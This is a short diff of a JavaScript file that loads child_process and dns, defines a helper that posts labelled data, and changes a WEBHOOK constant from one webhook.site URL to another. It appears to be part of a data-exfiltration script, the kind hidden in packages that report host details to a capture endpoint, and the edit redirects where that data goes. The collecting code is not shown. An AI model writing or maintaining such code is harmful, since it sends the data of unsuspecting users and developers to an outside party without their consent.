@@ -6,7 +6,7 @@ var child_process = require("child_process");
 var path = require("path");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/346bb9c4-0061-4036-a0c3-34429f8f73b3";
+var WEBHOOK = "https://webhook.site/51535094-1b41-495d-b7b6-235801e0f6c0";
 
 function post(label, data) {
   return new Promise(function (resolve) {
